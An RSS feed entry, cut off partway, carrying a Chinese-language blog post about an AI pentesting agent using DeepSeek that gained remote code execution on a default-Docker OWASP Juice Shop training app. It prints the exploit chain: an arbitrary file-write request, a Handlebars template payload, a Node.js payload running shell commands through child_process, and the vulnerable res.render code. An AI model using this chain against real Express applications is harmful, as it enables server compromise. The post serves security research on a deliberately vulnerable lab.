@@ -1,0 +1,226 @@
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom"><channel><title>cyku.tw – LLM</title><link>https://cyku.tw/tags/llm/</link><description>Recent content in LLM on cyku.tw</description><generator>Hugo -- gohugo.io</generator><language>zh-TW</language><lastBuildDate>Thu, 24 Dec 2026 00:11:00 +0800</lastBuildDate><atom:link href="https://cyku.tw/tags/llm/index.xml" rel="self" type="application/rss+xml"/><item><title>DeepSeek-V4.1-Flash 意外解開了 OWASP Juice Shop</title><link>https://cyku.tw/blog/deepseek-unexpectedly-solved-juice-shop/</link><pubDate>Thu, 24 Dec 2026 00:11:00 +0800</pubDate><guid>https://cyku.tw/blog/deepseek-unexpectedly-solved-juice-shop/</guid><description>
+&lt;p&gt;關於故事的起因，有天我如往常一樣隨手做些小實驗，正好想到之前討論熱烈的 ARTEX 還沒實際玩過，就想著來測試一番，又剛好碰上 DeepSeek-V4.1-Flash-1214 模型的更新，最後得到了意料之外的結果，也就是標題所說的：「&lt;strong&gt;它解開了 OWASP Juice Shop&lt;/strong&gt;」。更準確地說，「它成功 RCE 了預設 docker 環境下的 OWASP Juice Shop」，至於讓我感到驚訝的原因，就是我今天所要分享的內容。&lt;/p&gt;
+&lt;h2&gt;由 ARTEX 開始&lt;span class="hx:absolute hx:-mt-20" id="由-artex-開始"&gt;&lt;/span&gt;
+&lt;a href="#%e7%94%b1-artex-%e9%96%8b%e5%a7%8b" class="subheading-anchor" aria-label="此章節的永久連結"&gt;&lt;/a&gt;&lt;/h2&gt;&lt;p&gt;ARTEX 是一個由 LLM AI 驅動的持續性滲透測試工具，在 ARTEX 工具中，我首先關注到它的「engine loop」，這概念讓我覺得挺有趣的。假如你不知道它的 engine loop，簡單來說它是這樣一個迴圈：&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://cyku.tw/images/2026/12/deepseek-unexpectedly-solved-juice-shop-00.svg" alt="" data-zoomable loading="lazy" /&gt;&lt;/p&gt;
+&lt;ol&gt;
+&lt;li&gt;由 planner 角色根據目前的 fact 與 finding，提出新的 intent。&lt;/li&gt;
+&lt;li&gt;再由 worker 角色認領一項 intent 進行實際測試，給出新的 fact、finding。&lt;/li&gt;
+&lt;/ol&gt;
+&lt;p&gt;意圖 intent 代表要測試什麼；測試中觀察到的線索稱為 fact，找到的漏洞稱為 finding。系統反覆依據這些結果決定下一步，直到達成目標 goal。&lt;/p&gt;
+&lt;p&gt;為了後續更方便實驗、精細微調，我很快用 Claude vibe coding 出一套精簡後的工具，復刻了關鍵的 engine loop 概念，並特別加強了記錄方面的功能，雖不完美但已足以讓我後續更容易復盤 AI 的思考過程。&lt;/p&gt;
+&lt;p&gt;接著是挑選要介接的 model，正巧這段時間遇上 &lt;strong&gt;DeepSeek-V4.1-Flash-1214&lt;/strong&gt; 的更新，考量我沒什麼預算 (沒錢 💸)，外加看起來比較好玩，就果斷選擇它展開了實驗。&lt;/p&gt;
+&lt;h2&gt;OWASP Juice Shop 預設竟是安全的？&lt;span class="hx:absolute hx:-mt-20" id="owasp-juice-shop-預設竟是安全的"&gt;&lt;/span&gt;
+&lt;a href="#owasp-juice-shop-%e9%a0%90%e8%a8%ad%e7%ab%9f%e6%98%af%e5%ae%89%e5%85%a8%e7%9a%84" class="subheading-anchor" aria-label="此章節的永久連結"&gt;&lt;/a&gt;&lt;/h2&gt;&lt;p&gt;完成可測試的基本工具和介接 model 之後，下一個重點就是挑選實測目標。我請 Claude 幫我推薦開源的漏洞靶機專案，它首推給我的是名為 OWASP Juice Shop 的專案。在此之前，我從來沒聽過 Juice Shop，更不了解它上面有什麼題目，它的介紹是：&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;OWASP Juice Shop 是由 OWASP 維護的開源「刻意設計成有漏洞」的現代 Web 應用程式（採用 Node.js、Express 與 Angular），主要用於資安訓練、CTF 競賽、安全意識展示&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;並且官方有提供 &lt;a href="https://github.com/juice-shop/juice-shop#docker-container"target="_blank" rel="noopener"&gt;docker container&lt;/a&gt; 可以一鍵架設，所以我認為應該很適合作為第一次測試的標的。&lt;/p&gt;
+&lt;p&gt;我按照官方文件，用一行指令啟動 container，所有設定皆為&lt;strong&gt;預設&lt;/strong&gt;：&lt;/p&gt;
+&lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
+&lt;div&gt;&lt;pre&gt;&lt;code&gt;docker run --rm -p 127.0.0.1:3000:3000 bkimminich/juice-shop&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
+&lt;button
+class="hextra-code-copy-btn hx:group/copybtn hx:cursor-pointer hx:transition-all hx:active:opacity-50 hx:bg-primary-700/5 hx:border hx:border-black/5 hx:text-gray-600 hx:hover:text-gray-900 hx:rounded-md hx:p-1.5 hx:dark:bg-primary-300/10 hx:dark:border-white/10 hx:dark:text-gray-400 hx:dark:hover:text-gray-50"
+title="複製程式碼"
+aria-label="複製程式碼"
+data-copied-label="已複製！"
+&gt;
+&lt;div class="hextra-copy-icon hx:group-[.copied]/copybtn:hidden hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;div class="hextra-success-icon hx:hidden hx:group-[.copied]/copybtn:block hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;/button&gt;
+&lt;/div&gt;
+&lt;/div&gt;
+&lt;p&gt;由於是設計好的靶機，我下意識認為必定至少有一個題目是關於 &lt;strong&gt;RCE&lt;/strong&gt; 的漏洞，所以我直接告訴 AI 目標 goal 就是 RCE。&lt;/p&gt;
+&lt;p&gt;起初 AI 執行得非常順利，很快找到不少 finding，但隨著時間過去，它遲遲沒有找到任何一個 RCE，這讓我感到非常困惑。所以我上網查詢關於 Juice Shop 的 RCE 挑戰，第一筆搜尋結果就指出 &lt;code&gt;/profile&lt;/code&gt; API 下有一個 SSTI 可以達成，這看起來很 trivial，但為什麼 AI 跑這麼久還沒有解開呢？因此我決定稍微作弊。&lt;/p&gt;
+&lt;p&gt;幸好我有實作與 agent 互動的功能，讓我能夠隨時介入 engine loop 過程。我很直截了當地告訴 AI，那裡有個 SSTI，去測它：&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://cyku.tw/images/2026/12/deepseek-unexpectedly-solved-juice-shop-01.png" alt="" data-zoomable loading="lazy" /&gt;&lt;/p&gt;
+&lt;p&gt;它安排新測試的同時也回覆說其實早就測過，只是沒發現漏洞，這就更讓我感到不解，難道是 AI 沒想像中的那麼強大嗎？&lt;/p&gt;
+&lt;p&gt;我開始閱讀 OWASP Juice Shop 的文件，很快答案就浮出水面。文件中的章節 &lt;a href="https://pwning.owasp-juice.shop/companion-guide/latest/part1/challenges.html#_potentially_dangerous_challenges"target="_blank" rel="noopener"&gt;Potentially dangerous challenges&lt;/a&gt; 上就提到：&lt;/p&gt;
+&lt;blockquote&gt;
+&lt;p&gt;For safety reasons all potentially dangerous challenges are disabled (along with their underlying vulnerabilities) when a containerized environment is detected. By default, this applies to Docker and Heroku. Dangerous challenges are marked as 'unavailable' in the scoreboard as can be seen in the screenshot below.&lt;/p&gt;
+&lt;/blockquote&gt;
+&lt;p&gt;這解釋了為什麼 AI 明明測過卻沒找到漏洞，因為&lt;strong&gt;設計好的漏洞真的不存在&lt;/strong&gt;，我這台靶機的 scoreboard 也顯示這些題目為 unavailable：&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://cyku.tw/images/2026/12/deepseek-unexpectedly-solved-juice-shop-02.png" alt="" data-zoomable loading="lazy" /&gt;&lt;/p&gt;
+&lt;p&gt;不過這也沒關係，畢竟靶機上還有這麼多的漏洞，AI 將這個方向證偽後自然會去測試其他東西。&lt;/p&gt;
+&lt;h2&gt;DeepSeek：解開了！&lt;span class="hx:absolute hx:-mt-20" id="deepseek解開了"&gt;&lt;/span&gt;
+&lt;a href="#deepseek%e8%a7%a3%e9%96%8b%e4%ba%86" class="subheading-anchor" aria-label="此章節的永久連結"&gt;&lt;/a&gt;&lt;/h2&gt;&lt;p&gt;雖說預期 RCE 的漏洞題目不存在了，但我仍持續放著讓它自由測試，又過了一段時間，突然跳出通知說 DeepSeek 回報：「解開了！Goal 達成了！我 RCE 了！」，但這怎麼可能呢？&lt;/p&gt;
+&lt;p&gt;我查看提交的證據，顯示的 Response 內容怎麼看都是真的 RCE，不論是 pid、uid、hostname 或是根目錄的檔案列表，確確實實都是 RCE 後才能得到的內容。&lt;/p&gt;
+&lt;p&gt;&lt;img src="https://cyku.tw/images/2026/12/deepseek-unexpectedly-solved-juice-shop-03.png" alt="" data-zoomable loading="lazy" /&gt;&lt;/p&gt;
+&lt;p&gt;怎麼做的？&lt;/p&gt;
+&lt;p&gt;我開始復盤所有提交的證據，並很快釐清了 exploit 的方法。&lt;/p&gt;
+&lt;p&gt;DeepSeek 發現這個 API 可以把任意內容寫入伺服器上已知路徑的檔案，檔名固定為 &lt;code&gt;[數字].jpg&lt;/code&gt;。&lt;/p&gt;
+&lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
+&lt;div&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"&gt;&lt;code class="language-http" data-lang="http"&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;POST&lt;/span&gt; /profile/image/url &lt;span style="color:#66d9ef"&gt;HTTP&lt;/span&gt;&lt;span style="color:#f92672"&gt;/&lt;/span&gt;&lt;span style="color:#ae81ff"&gt;1.1&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;Host&lt;span style="color:#f92672"&gt;:&lt;/span&gt; &lt;span style="color:#ae81ff"&gt;[...]&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;Content-Type&lt;span style="color:#f92672"&gt;:&lt;/span&gt; &lt;span style="color:#ae81ff"&gt;application/x-www-form-urlencoded&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;Cookie&lt;span style="color:#f92672"&gt;:&lt;/span&gt; &lt;span style="color:#ae81ff"&gt;token=[...]&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;imageUrl=data%3Aapplication%2Fjavascript%3Bbase64%2C[任何 base64 的內容]&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
+&lt;button
+class="hextra-code-copy-btn hx:group/copybtn hx:cursor-pointer hx:transition-all hx:active:opacity-50 hx:bg-primary-700/5 hx:border hx:border-black/5 hx:text-gray-600 hx:hover:text-gray-900 hx:rounded-md hx:p-1.5 hx:dark:bg-primary-300/10 hx:dark:border-white/10 hx:dark:text-gray-400 hx:dark:hover:text-gray-50"
+title="複製程式碼"
+aria-label="複製程式碼"
+data-copied-label="已複製！"
+&gt;
+&lt;div class="hextra-copy-icon hx:group-[.copied]/copybtn:hidden hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;div class="hextra-success-icon hx:hidden hx:group-[.copied]/copybtn:block hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;/button&gt;
+&lt;/div&gt;
+&lt;/div&gt;
+&lt;p&gt;它利用這個 API 分別寫入兩個檔案：&lt;/p&gt;
+&lt;p&gt;&lt;strong&gt;49.jpg&lt;/strong&gt;&lt;/p&gt;
+&lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
+&lt;div&gt;&lt;pre&gt;&lt;code&gt;{{settings.view &amp;#34;x&amp;#34; opts}}&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
+&lt;button
+class="hextra-code-copy-btn hx:group/copybtn hx:cursor-pointer hx:transition-all hx:active:opacity-50 hx:bg-primary-700/5 hx:border hx:border-black/5 hx:text-gray-600 hx:hover:text-gray-900 hx:rounded-md hx:p-1.5 hx:dark:bg-primary-300/10 hx:dark:border-white/10 hx:dark:text-gray-400 hx:dark:hover:text-gray-50"
+title="複製程式碼"
+aria-label="複製程式碼"
+data-copied-label="已複製！"
+&gt;
+&lt;div class="hextra-copy-icon hx:group-[.copied]/copybtn:hidden hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;div class="hextra-success-icon hx:hidden hx:group-[.copied]/copybtn:block hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;/button&gt;
+&lt;/div&gt;
+&lt;/div&gt;
+&lt;p&gt;&lt;strong&gt;39.jpg&lt;/strong&gt;&lt;/p&gt;
+&lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
+&lt;div&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#66d9ef"&gt;var&lt;/span&gt; &lt;span style="color:#a6e22e"&gt;fs&lt;/span&gt;&lt;span style="color:#f92672"&gt;=&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;require&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;fs&amp;#39;&lt;/span&gt;), &lt;span style="color:#a6e22e"&gt;cp&lt;/span&gt;&lt;span style="color:#f92672"&gt;=&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;require&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;child_process&amp;#39;&lt;/span&gt;), &lt;span style="color:#a6e22e"&gt;os&lt;/span&gt;&lt;span style="color:#f92672"&gt;=&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;require&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;os&amp;#39;&lt;/span&gt;);
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#66d9ef"&gt;var&lt;/span&gt; &lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;&lt;span style="color:#f92672"&gt;=&lt;/span&gt;[];
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;time=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#66d9ef"&gt;new&lt;/span&gt; Date().&lt;span style="color:#a6e22e"&gt;toISOString&lt;/span&gt;());
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;pid=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;process&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;pid&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#e6db74"&gt;&amp;#39; uid=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;process&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;getuid&lt;/span&gt;&lt;span style="color:#f92672"&gt;?&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;process&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;getuid&lt;/span&gt;()&lt;span style="color:#f92672"&gt;:&lt;/span&gt;&lt;span style="color:#e6db74"&gt;&amp;#39;n/a&amp;#39;&lt;/span&gt;));
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;cwd=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;process&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;cwd&lt;/span&gt;()&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#e6db74"&gt;&amp;#39; node=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;process&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;version&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#e6db74"&gt;&amp;#39; host=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;os&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;hostname&lt;/span&gt;());
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;root=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;fs&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;readdirSync&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;/&amp;#39;&lt;/span&gt;).&lt;span style="color:#a6e22e"&gt;join&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;,&amp;#39;&lt;/span&gt;));
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;bin=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;fs&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;readdirSync&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;/bin&amp;#39;&lt;/span&gt;).&lt;span style="color:#a6e22e"&gt;slice&lt;/span&gt;(&lt;span style="color:#ae81ff"&gt;0&lt;/span&gt;,&lt;span style="color:#ae81ff"&gt;60&lt;/span&gt;).&lt;span style="color:#a6e22e"&gt;join&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;,&amp;#39;&lt;/span&gt;));
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;[&lt;span style="color:#e6db74"&gt;&amp;#39;/bin/sh&amp;#39;&lt;/span&gt;,&lt;span style="color:#e6db74"&gt;&amp;#39;/usr/bin/id&amp;#39;&lt;/span&gt;,&lt;span style="color:#e6db74"&gt;&amp;#39;/bin/busybox&amp;#39;&lt;/span&gt;,&lt;span style="color:#e6db74"&gt;&amp;#39;/usr/bin/env&amp;#39;&lt;/span&gt;].&lt;span style="color:#a6e22e"&gt;forEach&lt;/span&gt;(&lt;span style="color:#66d9ef"&gt;function&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;p&lt;/span&gt;){&lt;span style="color:#66d9ef"&gt;try&lt;/span&gt;{&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;p&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#e6db74"&gt;&amp;#39; exists=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;fs&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;existsSync&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;p&lt;/span&gt;))}&lt;span style="color:#66d9ef"&gt;catch&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;e&lt;/span&gt;){}});
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#66d9ef"&gt;try&lt;/span&gt;{&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;execFile_sh_id=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;cp&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;execFileSync&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;/bin/sh&amp;#39;&lt;/span&gt;,[&lt;span style="color:#e6db74"&gt;&amp;#39;-c&amp;#39;&lt;/span&gt;,&lt;span style="color:#e6db74"&gt;&amp;#39;id&amp;#39;&lt;/span&gt;]).&lt;span style="color:#a6e22e"&gt;toString&lt;/span&gt;().&lt;span style="color:#a6e22e"&gt;trim&lt;/span&gt;())}&lt;span style="color:#66d9ef"&gt;catch&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;e&lt;/span&gt;){&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;execFile_sh_err=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;e&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;message&lt;/span&gt;)}
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#66d9ef"&gt;try&lt;/span&gt;{&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;execSync_id=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;cp&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;execSync&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;id&amp;#39;&lt;/span&gt;).&lt;span style="color:#a6e22e"&gt;toString&lt;/span&gt;().&lt;span style="color:#a6e22e"&gt;trim&lt;/span&gt;())}&lt;span style="color:#66d9ef"&gt;catch&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;e&lt;/span&gt;){&lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;push&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;execSync_err=&amp;#39;&lt;/span&gt;&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#a6e22e"&gt;e&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;message&lt;/span&gt;)}
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;fs&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;writeFileSync&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;/juice-shop/ftp/[...].md&amp;#39;&lt;/span&gt;, &lt;span style="color:#a6e22e"&gt;out&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;join&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;\n&amp;#39;&lt;/span&gt;)&lt;span style="color:#f92672"&gt;+&lt;/span&gt;&lt;span style="color:#e6db74"&gt;&amp;#39;\n&amp;#39;&lt;/span&gt;);
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#a6e22e"&gt;module&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;exports&lt;/span&gt;&lt;span style="color:#f92672"&gt;=&lt;/span&gt;{&lt;span style="color:#a6e22e"&gt;__express&lt;/span&gt;&lt;span style="color:#f92672"&gt;:&lt;/span&gt;&lt;span style="color:#66d9ef"&gt;function&lt;/span&gt;(){&lt;span style="color:#66d9ef"&gt;return&lt;/span&gt; &lt;span style="color:#e6db74"&gt;&amp;#39;[...]&amp;#39;&lt;/span&gt;}};&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
+&lt;button
+class="hextra-code-copy-btn hx:group/copybtn hx:cursor-pointer hx:transition-all hx:active:opacity-50 hx:bg-primary-700/5 hx:border hx:border-black/5 hx:text-gray-600 hx:hover:text-gray-900 hx:rounded-md hx:p-1.5 hx:dark:bg-primary-300/10 hx:dark:border-white/10 hx:dark:text-gray-400 hx:dark:hover:text-gray-50"
+title="複製程式碼"
+aria-label="複製程式碼"
+data-copied-label="已複製！"
+&gt;
+&lt;div class="hextra-copy-icon hx:group-[.copied]/copybtn:hidden hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;div class="hextra-success-icon hx:hidden hx:group-[.copied]/copybtn:block hx:pointer-events-none hx:h-4 hx:w-4"&gt;&lt;/div&gt;
+&lt;/button&gt;
+&lt;/div&gt;
+&lt;/div&gt;
+&lt;p&gt;接著它在一個 API &lt;code&gt;/dataerasure&lt;/code&gt; 功能發現 Express 體系下一種特殊的漏洞，在呼叫 &lt;code&gt;res.render&lt;/code&gt; 時的錯誤寫法造成 render option 被汙染的漏洞，如下方程式碼片段：&lt;/p&gt;
+&lt;div class="hextra-code-block hx:relative hx:mt-6 hx:first:mt-0 hx:group/code"&gt;
+&lt;div&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"&gt;&lt;code class="language-javascript" data-lang="javascript"&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;&lt;span style="color:#66d9ef"&gt;if&lt;/span&gt; (&lt;span style="color:#a6e22e"&gt;req&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;body&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;layout&lt;/span&gt; &lt;span style="color:#f92672"&gt;&amp;amp;&amp;amp;&lt;/span&gt; &lt;span style="color:#a6e22e"&gt;utils&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;isChallengeEnabled&lt;/span&gt;(&lt;span style="color:#a6e22e"&gt;datacache_1&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;challenges&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;lfrChallenge&lt;/span&gt;)) {
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; &lt;span style="color:#75715e"&gt;// ... (lfrChallenge 在 Docker 下被 disabled，這一支不會跑)
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;} &lt;span style="color:#66d9ef"&gt;else&lt;/span&gt; {
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; &lt;span style="color:#a6e22e"&gt;res&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;render&lt;/span&gt;(&lt;span style="color:#e6db74"&gt;&amp;#39;dataErasureResult&amp;#39;&lt;/span&gt;, {
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; ...&lt;span style="color:#a6e22e"&gt;req&lt;/span&gt;.&lt;span style="color:#a6e22e"&gt;body&lt;/span&gt;, &lt;span style="color:#75715e"&gt;// ← 整個 body 被展開進 render options，layout / opts 由此進去
+&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; ...&lt;span style="color:#a6e22e"&gt;themeVars&lt;/span&gt;
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt; });
+&lt;/span&gt;&lt;/span&gt;&lt;span style="display:flex;"&gt;&lt;span&gt;}&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/div&gt;&lt;div class="hextra-code-copy-btn-container hx:opacity-0 hx:transition hx:group-hover/code:opacity-100 hx:flex hx:gap-1 hx:absolute hx:m-[11px] hx:right-0 hx:top-0"&gt;
+&lt;button
